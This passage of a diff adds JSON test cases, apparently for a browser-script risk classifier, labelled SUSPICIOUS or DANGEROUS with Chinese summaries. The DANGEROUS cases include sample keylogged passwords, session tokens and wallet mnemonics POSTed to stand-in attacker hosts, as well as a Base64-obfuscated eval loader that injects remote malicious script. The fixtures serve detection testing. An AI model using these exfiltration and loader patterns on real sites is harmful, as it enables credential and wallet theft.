+    "id": "SUSPICIOUS-040",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #40",
+    "payload": {
+      "domain": "survey-reward-40.top",
+      "events": [
+        {
+          "category": "navigation",
+          "risk_level": "MEDIUM",
+          "action": "redirect to external tracker-hub-40.club",
+          "summary": "腳本在載入 3 秒後自動透過 location.href 跳轉至未知名稱的外部網域",
+          "evidence": {
+            "url": "https://tracker-hub-40.club/landing?ref=40",
+            "isSameOrigin": false,
+            "stackTrace": "at autoRedirect (landing.js:88)"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-041",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #41",
+    "payload": {
+      "domain": "unknown-utility-41.xyz",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "HIGH",
+          "action": "keydown listener on window/document (global)",
+          "summary": "在全域 window 上註冊了 keydown 監聽器，但目前尚未觀察到跨域發送行為",
+          "evidence": {
+            "eventType": "keydown",
+            "targetElement": "window (global)",
+            "stackTrace": "at initHotkeys (main.js:108)"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-042",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #42",
+    "payload": {
+      "domain": "fast-tools-42.info",
+      "events": [
+        {
+          "category": "dynamic-execution",
+          "risk_level": "MEDIUM",
+          "action": "eval/Function dynamic execution",
+          "summary": "使用 eval() 執行了動態計算表達式",
+          "evidence": {
+            "codePreview": "var result = (function(a, b){ return a * 42 + b; })(10, 20);",
+            "stackTrace": "at calc (formula.js:33)"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-043",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #43",
+    "payload": {
+      "domain": "free-cloud-storage-43.biz",
+      "events": [
+        {
+          "category": "cookie-storage",
+          "risk_level": "MEDIUM",
+          "action": "access key \"session_token\"",
+          "summary": "腳本密集讀取了包含敏感關鍵字的 localStorage key",
+          "evidence": {
+            "key": "session_token",
+            "stackTrace": "at inspectStorage (analytics.js:77)"
+          },
+          "count": 5
+        },
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "POST to /api/telemetry",
+          "summary": "向同源統計端點發送了不包含 token 的心跳請求",
+          "evidence": {
+            "url": "https://free-cloud-storage-43.biz/api/telemetry",
+            "method": "POST",
+            "isSameOrigin": true,
+            "bodyPreview": "{\"ping\":1}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-044",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #44",
+    "payload": {
+      "domain": "video-converter-44.online",
+      "events": [
+        {
+          "category": "dom-mutation",
+          "risk_level": "MEDIUM",
+          "action": "inject script/iframe",
+          "summary": "動態插入了尺寸為 0x0 的不可見 iframe，指向未知第三方網域",
+          "evidence": {
+            "elementSnippet": "<iframe src=\"https://ad-syndication-44.cc/slot\" width=\"0\" height=\"0\" style=\"display:none\"></iframe>"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-045",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #45",
+    "payload": {
+      "domain": "survey-reward-45.top",
+      "events": [
+        {
+          "category": "navigation",
+          "risk_level": "MEDIUM",
+          "action": "redirect to external tracker-hub-45.club",
+          "summary": "腳本在載入 3 秒後自動透過 location.href 跳轉至未知名稱的外部網域",
+          "evidence": {
+            "url": "https://tracker-hub-45.club/landing?ref=45",
+            "isSameOrigin": false,
+            "stackTrace": "at autoRedirect (landing.js:88)"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-046",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #46",
+    "payload": {
+      "domain": "unknown-utility-46.xyz",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "HIGH",
+          "action": "keydown listener on window/document (global)",
+          "summary": "在全域 window 上註冊了 keydown 監聽器，但目前尚未觀察到跨域發送行為",
+          "evidence": {
+            "eventType": "keydown",
+            "targetElement": "window (global)",
+            "stackTrace": "at initHotkeys (main.js:108)"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-047",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #47",
+    "payload": {
+      "domain": "fast-tools-47.info",
+      "events": [
+        {
+          "category": "dynamic-execution",
+          "risk_level": "MEDIUM",
+          "action": "eval/Function dynamic execution",
+          "summary": "使用 eval() 執行了動態計算表達式",
+          "evidence": {
+            "codePreview": "var result = (function(a, b){ return a * 47 + b; })(10, 20);",
+            "stackTrace": "at calc (formula.js:33)"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-048",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #48",
+    "payload": {
+      "domain": "free-cloud-storage-48.biz",
+      "events": [
+        {
+          "category": "cookie-storage",
+          "risk_level": "MEDIUM",
+          "action": "access key \"session_token\"",
+          "summary": "腳本密集讀取了包含敏感關鍵字的 localStorage key",
+          "evidence": {
+            "key": "session_token",
+            "stackTrace": "at inspectStorage (analytics.js:77)"
+          },
+          "count": 5
+        },
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "POST to /api/telemetry",
+          "summary": "向同源統計端點發送了不包含 token 的心跳請求",
+          "evidence": {
+            "url": "https://free-cloud-storage-48.biz/api/telemetry",
+            "method": "POST",
+            "isSameOrigin": true,
+            "bodyPreview": "{\"ping\":1}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-049",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #49",
+    "payload": {
+      "domain": "video-converter-49.online",
+      "events": [
+        {
+          "category": "dom-mutation",
+          "risk_level": "MEDIUM",
+          "action": "inject script/iframe",
+          "summary": "動態插入了尺寸為 0x0 的不可見 iframe，指向未知第三方網域",
+          "evidence": {
+            "elementSnippet": "<iframe src=\"https://ad-syndication-49.cc/slot\" width=\"0\" height=\"0\" style=\"display:none\"></iframe>"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-050",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #50",
+    "payload": {
+      "domain": "survey-reward-50.top",
+      "events": [
+        {
+          "category": "navigation",
+          "risk_level": "MEDIUM",
+          "action": "redirect to external tracker-hub-50.club",
+          "summary": "腳本在載入 3 秒後自動透過 location.href 跳轉至未知名稱的外部網域",
+          "evidence": {
+            "url": "https://tracker-hub-50.club/landing?ref=50",
+            "isSameOrigin": false,
+            "stackTrace": "at autoRedirect (landing.js:88)"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-051",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #51",
+    "payload": {
+      "domain": "unknown-utility-51.xyz",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "HIGH",
+          "action": "keydown listener on window/document (global)",
+          "summary": "在全域 window 上註冊了 keydown 監聽器，但目前尚未觀察到跨域發送行為",
+          "evidence": {
+            "eventType": "keydown",
+            "targetElement": "window (global)",
+            "stackTrace": "at initHotkeys (main.js:108)"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-052",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #52",
+    "payload": {
+      "domain": "fast-tools-52.info",
+      "events": [
+        {
+          "category": "dynamic-execution",
+          "risk_level": "MEDIUM",
+          "action": "eval/Function dynamic execution",
+          "summary": "使用 eval() 執行了動態計算表達式",
+          "evidence": {
+            "codePreview": "var result = (function(a, b){ return a * 52 + b; })(10, 20);",
+            "stackTrace": "at calc (formula.js:33)"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-053",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #53",
+    "payload": {
+      "domain": "free-cloud-storage-53.biz",
+      "events": [
+        {
+          "category": "cookie-storage",
+          "risk_level": "MEDIUM",
+          "action": "access key \"session_token\"",
+          "summary": "腳本密集讀取了包含敏感關鍵字的 localStorage key",
+          "evidence": {
+            "key": "session_token",
+            "stackTrace": "at inspectStorage (analytics.js:77)"
+          },
+          "count": 5
+        },
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "POST to /api/telemetry",
+          "summary": "向同源統計端點發送了不包含 token 的心跳請求",
+          "evidence": {
+            "url": "https://free-cloud-storage-53.biz/api/telemetry",
+            "method": "POST",
+            "isSameOrigin": true,
+            "bodyPreview": "{\"ping\":1}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-054",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #54",
+    "payload": {
+      "domain": "video-converter-54.online",
+      "events": [
+        {
+          "category": "dom-mutation",
+          "risk_level": "MEDIUM",
+          "action": "inject script/iframe",
+          "summary": "動態插入了尺寸為 0x0 的不可見 iframe，指向未知第三方網域",
+          "evidence": {
+            "elementSnippet": "<iframe src=\"https://ad-syndication-54.cc/slot\" width=\"0\" height=\"0\" style=\"display:none\"></iframe>"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-055",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #55",
+    "payload": {
+      "domain": "survey-reward-55.top",
+      "events": [
+        {
+          "category": "navigation",
+          "risk_level": "MEDIUM",
+          "action": "redirect to external tracker-hub-55.club",
+          "summary": "腳本在載入 3 秒後自動透過 location.href 跳轉至未知名稱的外部網域",
+          "evidence": {
+            "url": "https://tracker-hub-55.club/landing?ref=55",
+            "isSameOrigin": false,
+            "stackTrace": "at autoRedirect (landing.js:88)"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-056",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #56",
+    "payload": {
+      "domain": "unknown-utility-56.xyz",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "HIGH",
+          "action": "keydown listener on window/document (global)",
+          "summary": "在全域 window 上註冊了 keydown 監聽器，但目前尚未觀察到跨域發送行為",
+          "evidence": {
+            "eventType": "keydown",
+            "targetElement": "window (global)",
+            "stackTrace": "at initHotkeys (main.js:108)"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-057",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #57",
+    "payload": {
+      "domain": "fast-tools-57.info",
+      "events": [
+        {
+          "category": "dynamic-execution",
+          "risk_level": "MEDIUM",
+          "action": "eval/Function dynamic execution",
+          "summary": "使用 eval() 執行了動態計算表達式",
+          "evidence": {
+            "codePreview": "var result = (function(a, b){ return a * 57 + b; })(10, 20);",
+            "stackTrace": "at calc (formula.js:33)"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-058",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #58",
+    "payload": {
+      "domain": "free-cloud-storage-58.biz",
+      "events": [
+        {
+          "category": "cookie-storage",
+          "risk_level": "MEDIUM",
+          "action": "access key \"session_token\"",
+          "summary": "腳本密集讀取了包含敏感關鍵字的 localStorage key",
+          "evidence": {
+            "key": "session_token",
+            "stackTrace": "at inspectStorage (analytics.js:77)"
+          },
+          "count": 5
+        },
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "POST to /api/telemetry",
+          "summary": "向同源統計端點發送了不包含 token 的心跳請求",
+          "evidence": {
+            "url": "https://free-cloud-storage-58.biz/api/telemetry",
+            "method": "POST",
+            "isSameOrigin": true,
+            "bodyPreview": "{\"ping\":1}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-059",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #59",
+    "payload": {
+      "domain": "video-converter-59.online",
+      "events": [
+        {
+          "category": "dom-mutation",
+          "risk_level": "MEDIUM",
+          "action": "inject script/iframe",
+          "summary": "動態插入了尺寸為 0x0 的不可見 iframe，指向未知第三方網域",
+          "evidence": {
+            "elementSnippet": "<iframe src=\"https://ad-syndication-59.cc/slot\" width=\"0\" height=\"0\" style=\"display:none\"></iframe>"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-060",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #60",
+    "payload": {
+      "domain": "survey-reward-60.top",
+      "events": [
+        {
+          "category": "navigation",
+          "risk_level": "MEDIUM",
+          "action": "redirect to external tracker-hub-60.club",
+          "summary": "腳本在載入 3 秒後自動透過 location.href 跳轉至未知名稱的外部網域",
+          "evidence": {
+            "url": "https://tracker-hub-60.club/landing?ref=60",
+            "isSameOrigin": false,
+            "stackTrace": "at autoRedirect (landing.js:88)"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-001",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #1",
+    "payload": {
+      "domain": "fake-bank-login-1.com",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "HIGH",
+          "action": "keydown listener on password field",
+          "summary": "在密碼輸入框 <input type=\"password\"> 上監聽鍵盤輸入",
+          "evidence": {
+            "eventType": "keydown",
+            "targetElement": "<input type=\"password\" id=\"login_pw\">",
+            "relatedField": "password"
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "HIGH",
+          "action": "POST to evil-dropzone-1.xyz",
+          "summary": "將鍵盤側錄內容即時透過跨域 POST 傳送至外部惡意伺服器",
+          "evidence": {
+            "url": "https://evil-dropzone-1.xyz/collect/keys",
+            "method": "POST",
+            "isSameOrigin": false,
+            "bodyPreview": "{\"keystrokes\":\"SuperSecretPassword!1\",\"target\":\"fake-bank-login-1.com\"}"
+          },
+          "count": 3
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-002",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #2",
+    "payload": {
+      "domain": "account-verify-phish-2.net",
+      "events": [
+        {
+          "category": "cookie-storage",
+          "risk_level": "HIGH",
+          "action": "access key \"jwt_access_token\"",
+          "summary": "讀取了儲存於 localStorage 中的授權 Token",
+          "evidence": {
+            "key": "jwt_access_token"
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "HIGH",
+          "action": "POST to attacker-c2-2.ru",
+          "summary": "竊取使用者的 Session Token 並跨域外洩至外部攻擊者伺服器",
+          "evidence": {
+            "url": "https://attacker-c2-2.ru/exfil/token",
+            "method": "POST",
+            "isSameOrigin": false,
+            "bodyPreview": "{\"stolen_token\":\"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.payload_2\",\"cookie\":\"sessionid=sec_2\"}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-003",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #3",
+    "payload": {
+      "domain": "malware-dropper-3.cc",
+      "events": [
+        {
+          "category": "dynamic-execution",
+          "risk_level": "HIGH",
+          "action": "eval/Function dynamic execution",
+          "summary": "使用 eval 動態執行經過 Base64 惡意混淆的攻擊載荷",
+          "evidence": {
+            "codePreview": "eval(atob(\"KGZ1bmN0aW9uKCl7dmFyIHM9ZG9jdW1lbnQuY3JlYXRlRWxlbWVudCgnc2NyaXB0Jyk7cy5zcmM9J2h0dHBzOi8vbWFsd2FyZS54eXovZXhwLmpzJztkb2N1bWVudC5oZWFkLmFwcGVuZENoaWxkKHMpO30pKCk=\"));",
+            "stackTrace": "at executeExploit (exploit.js:12)"
+          },
+          "count": 1
+        },
+        {
+          "category": "dom-mutation",
+          "risk_level": "HIGH",
+          "action": "inject script/iframe from exploit-cdn-3.org",
+          "summary": "動態注入跨域遠端惡意腳本",
+          "evidence": {
+            "elementSnippet": "<script src=\"https://exploit-cdn-3.org/payload.js\"></script>",
+            "isSameOrigin": false
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-004",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #4",
+    "payload": {
+      "domain": "crypto-wallet-fake-4.pw",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "HIGH",
+          "action": "copy listener on window",
+          "summary": "監聽使用者剪貼簿複製事件（剪貼簿劫持攻擊）",
+          "evidence": {
+            "eventType": "copy",
+            "targetElement": "window (global)"
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "HIGH",
+          "action": "POST to clip-hijacker-4.io",
+          "summary": "攔截剪貼簿中的助記詞與私鑰並傳送到外部盜取伺服器",
+          "evidence": {
+            "url": "https://clip-hijacker-4.io/steal/mnemonic",
+            "method": "POST",
+            "isSameOrigin": false,
+            "bodyPreview": "{\"clipboard\":\"abandon ability able about above absent absorb abstract abuse access\"}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-005",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #5",
+    "payload": {
+      "domain": "fake-bank-login-5.com",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "HIGH",
+          "action": "keydown listener on password field",
+          "summary": "在密碼輸入框 <input type=\"password\"> 上監聽鍵盤輸入",
+          "evidence": {
+            "eventType": "keydown",
+            "targetElement": "<input type=\"password\" id=\"login_pw\">",
+            "relatedField": "password"
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "HIGH",
+          "action": "POST to evil-dropzone-5.xyz",
+          "summary": "將鍵盤側錄內容即時透過跨域 POST 傳送至外部惡意伺服器",
+          "evidence": {
+            "url": "https://evil-dropzone-5.xyz/collect/keys",
+            "method": "POST",
+            "isSameOrigin": false,
+            "bodyPreview": "{\"keystrokes\":\"SuperSecretPassword!5\",\"target\":\"fake-bank-login-5.com\"}"
+          },
+          "count": 3
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-006",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #6",
+    "payload": {
+      "domain": "account-verify-phish-6.net",
+      "events": [
+        {
+          "category": "cookie-storage",
+          "risk_level": "HIGH",
+          "action": "access key \"jwt_access_token\"",
+          "summary": "讀取了儲存於 localStorage 中的授權 Token",
+          "evidence": {
+            "key": "jwt_access_token"
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "HIGH",
+          "action": "POST to attacker-c2-6.ru",
+          "summary": "竊取使用者的 Session Token 並跨域外洩至外部攻擊者伺服器",
+          "evidence": {
+            "url": "https://attacker-c2-6.ru/exfil/token",
+            "method": "POST",
+            "isSameOrigin": false,
+            "bodyPreview": "{\"stolen_token\":\"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.payload_6\",\"cookie\":\"sessionid=sec_6\"}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-007",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #7",
+    "payload": {
+      "domain": "malware-dropper-7.cc",
+      "events": [
+        {
+          "category": "dynamic-execution",
+          "risk_level": "HIGH",
+          "action": "eval/Function dynamic execution",
+          "summary": "使用 eval 動態執行經過 Base64 惡意混淆的攻擊載荷",
+          "evidence": {
+            "codePreview": "eval(atob(\"KGZ1bmN0aW9uKCl7dmFyIHM9ZG9jdW1lbnQuY3JlYXRlRWxlbWVudCgnc2NyaXB0Jyk7cy5zcmM9J2h0dHBzOi8vbWFsd2FyZS54eXovZXhwLmpzJztkb2N1bWVudC5oZWFkLmFwcGVuZENoaWxkKHMpO30pKCk=\"));",
+            "stackTrace": "at executeExploit (exploit.js:12)"
+          },
+          "count": 1
+        },
+        {
+          "category": "dom-mutation",
+          "risk_level": "HIGH",
+          "action": "inject script/iframe from exploit-cdn-7.org",
+          "summary": "動態注入跨域遠端惡意腳本",
+          "evidence": {
+            "elementSnippet": "<script src=\"https://exploit-cdn-7.org/payload.js\"></script>",
+            "isSameOrigin": false
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-008",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #8",
+    "payload": {
+      "domain": "crypto-wallet-fake-8.pw",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "HIGH",
+          "action": "copy listener on window",
+          "summary": "監聽使用者剪貼簿複製事件（剪貼簿劫持攻擊）",
+          "evidence": {
+            "eventType": "copy",
+            "targetElement": "window (global)"
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "HIGH",
+          "action": "POST to clip-hijacker-8.io",
+          "summary": "攔截剪貼簿中的助記詞與私鑰並傳送到外部盜取伺服器",
+          "evidence": {
+            "url": "https://clip-hijacker-8.io/steal/mnemonic",
+            "method": "POST",
+            "isSameOrigin": false,
+            "bodyPreview": "{\"clipboard\":\"abandon ability able about above absent absorb abstract abuse access\"}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-009",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #9",
+    "payload": {
+      "domain": "fake-bank-login-9.com",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "HIGH",
+          "action": "keydown listener on password field",
+          "summary": "在密碼輸入框 <input type=\"password\"> 上監聽鍵盤輸入",
+          "evidence": {
+            "eventType": "keydown",
+            "targetElement": "<input type=\"password\" id=\"login_pw\">",
+            "relatedField": "password"
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "HIGH",
+          "action": "POST to evil-dropzone-9.xyz",
+          "summary": "將鍵盤側錄內容即時透過跨域 POST 傳送至外部惡意伺服器",
+          "evidence": {
+            "url": "https://evil-dropzone-9.xyz/collect/keys",
+            "method": "POST",
+            "isSameOrigin": false,
+            "bodyPreview": "{\"keystrokes\":\"SuperSecretPassword!9\",\"target\":\"fake-bank-login-9.com\"}"
+          },
+          "count": 3
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-010",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #10",
+    "payload": {
+      "domain": "account-verify-phish-10.net",
+      "events": [
+        {
+          "category": "cookie-storage",
+          "risk_level": "HIGH",
+          "action": "access key \"jwt_access_token\"",
+          "summary": "讀取了儲存於 localStorage 中的授權 Token",
+          "evidence": {
+            "key": "jwt_access_token"
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "HIGH",
+          "action": "POST to attacker-c2-10.ru",
+          "summary": "竊取使用者的 Session Token 並跨域外洩至外部攻擊者伺服器",
+          "evidence": {
+            "url": "https://attacker-c2-10.ru/exfil/token",
+            "method": "POST",
+            "isSameOrigin": false,
+            "bodyPreview": "{\"stolen_token\":\"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.payload_10\",\"cookie\":\"sessionid=sec_10\"}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-011",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #11",
+    "payload": {
+      "domain": "malware-dropper-11.cc",
+      "events": [
+        {
+          "category": "dynamic-execution",
+          "risk_level": "HIGH",
+          "action": "eval/Function dynamic execution",
+          "summary": "使用 eval 動態執行經過 Base64 惡意混淆的攻擊載荷",
+          "evidence": {
+            "codePreview": "eval(atob(\"KGZ1bmN0aW9uKCl7dmFyIHM9ZG9jdW1lbnQuY3JlYXRlRWxlbWVudCgnc2NyaXB0Jyk7cy5zcmM9J2h0dHBzOi8vbWFsd2FyZS54eXovZXhwLmpzJztkb2N1bWVudC5oZWFkLmFwcGVuZENoaWxkKHMpO30pKCk=\"));",
+            "stackTrace": "at executeExploit (exploit.js:12)"
+          },
+          "count": 1
+        },
+        {
+          "category": "dom-mutation",
+          "risk_level": "HIGH",
+          "action": "inject script/iframe from exploit-cdn-11.org",
+          "summary": "動態注入跨域遠端惡意腳本",
+          "evidence": {
+            "elementSnippet": "<script src=\"https://exploit-cdn-11.org/payload.js\"></script>",
+            "isSameOrigin": false
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-012",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #12",
+    "payload": {
+      "domain": "crypto-wallet-fake-12.pw",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "HIGH",
+          "action": "copy listener on window",
+          "summary": "監聽使用者剪貼簿複製事件（剪貼簿劫持攻擊）",
+          "evidence": {
+            "eventType": "copy",
+            "targetElement": "window (global)"
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "HIGH",
+          "action": "POST to clip-hijacker-12.io",
+          "summary": "攔截剪貼簿中的助記詞與私鑰並傳送到外部盜取伺服器",
+          "evidence": {
+            "url": "https://clip-hijacker-12.io/steal/mnemonic",
+            "method": "POST",
+            "isSameOrigin": false,
+            "bodyPreview": "{\"clipboard\":\"abandon ability able about above absent absorb abstract abuse access\"}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-013",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #13",
+    "payload": {
+      "domain": "fake-bank-login-13.com",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "HIGH",
+          "action": "keydown listener on password field",
+          "summary": "在密碼輸入框 <input type=\"password\"> 上監聽鍵盤輸入",
+          "evidence": {
+            "eventType": "keydown",
+            "targetElement": "<input type=\"password\" id=\"login_pw\">",
+            "relatedField": "password"
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "HIGH",
+          "action": "POST to evil-dropzone-13.xyz",
+          "summary": "將鍵盤側錄內容即時透過跨域 POST 傳送至外部惡意伺服器",
+          "evidence": {
+            "url": "https://evil-dropzone-13.xyz/collect/keys",
+            "method": "POST",
+            "isSameOrigin": false,
+            "bodyPreview": "{\"keystrokes\":\"SuperSecretPassword!13\",\"target\":\"fake-bank-login-13.com\"}"
+          },
+          "count": 3
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-014",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #14",
+    "payload": {
+      "domain": "account-verify-phish-14.net",
+      "events": [
+        {
+          "category": "cookie-storage",
+          "risk_level": "HIGH",
+          "action": "access key \"jwt_access_token\"",
+          "summary": "讀取了儲存於 localStorage 中的授權 Token",
+          "evidence": {
+            "key": "jwt_access_token"
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "HIGH",
+          "action": "POST to attacker-c2-14.ru",
+          "summary": "竊取使用者的 Session Token 並跨域外洩至外部攻擊者伺服器",
+          "evidence": {
+            "url": "https://attacker-c2-14.ru/exfil/token",
+            "method": "POST",
+            "isSameOrigin": false,
+            "bodyPreview": "{\"stolen_token\":\"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.payload_14\",\"cookie\":\"sessionid=sec_14\"}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-015",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #15",
+    "payload": {
+      "domain": "malware-dropper-15.cc",
+      "events": [
+        {
+          "category": "dynamic-execution",
+          "risk_level": "HIGH",
+          "action": "eval/Function dynamic execution",
+          "summary": "使用 eval 動態執行經過 Base64 惡意混淆的攻擊載荷",
+          "evidence": {
+            "codePreview": "eval(atob(\"KGZ1bmN0aW9uKCl7dmFyIHM9ZG9jdW1lbnQuY3JlYXRlRWxlbWVudCgnc2NyaXB0Jyk7cy5zcmM9J2h0dHBzOi8vbWFsd2FyZS54eXovZXhwLmpzJztkb2N1bWVudC5oZWFkLmFwcGVuZENoaWxkKHMpO30pKCk=\"));",
+            "stackTrace": "at executeExploit (exploit.js:12)"
+          },
+          "count": 1
+        },
+        {
+          "category": "dom-mutation",
+          "risk_level": "HIGH",
+          "action": "inject script/iframe from exploit-cdn-15.org",
+          "summary": "動態注入跨域遠端惡意腳本",
+          "evidence": {
+            "elementSnippet": "<script src=\"https://exploit-cdn-15.org/payload.js\"></script>",
+            "isSameOrigin": false
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "DANGEROUS-016",
+    "expected": "DANGEROUS",
+    "description": "明確惡意攻擊與外洩行為 #16",
+    "payload": {
+      "domain": "crypto-wallet-fake-16.pw",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "HIGH",
+          "action": "copy listener on window",
+          "summary": "監聽使用者剪貼簿複製事件（剪貼簿劫持攻擊）",
+          "evidence": {
+            "eventType": "copy",
+            "targetElement": "window (global)"
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "HIGH",
+          "action": "POST to clip-hijacker-16.io",
